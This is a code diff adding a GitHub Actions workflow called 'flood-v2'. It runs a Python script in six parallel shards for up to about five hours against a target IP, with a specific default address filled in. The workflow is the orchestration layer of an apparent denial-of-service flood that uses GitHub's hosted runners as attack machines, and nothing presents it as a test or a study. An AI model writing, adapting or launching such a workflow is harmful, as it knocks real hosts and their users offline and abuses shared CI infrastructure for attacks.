@@ -1,0 +1,35 @@
+name: flood-v2
+
+on:
+  workflow_dispatch:
+    inputs:
+      target:
+        description: "IP cible"
+        default: "193.253.37.14"
+        required: false
+
+concurrency:
+  group: flood-v2
+  cancel-in-progress: false
+
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 320
+    strategy:
+      fail-fast: false
+      max-parallel: 8
+      matrix:
+        shard: [0, 1, 2, 3, 4, 5]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: run
+        env:
+          TARGET: ${{ inputs.target || '193.253.37.14' }}
+          SHARD: ${{ matrix.shard }}
+          SHARDS: "6"
+          MAX_RUNTIME: "18000"
+        run: python mainv2.py
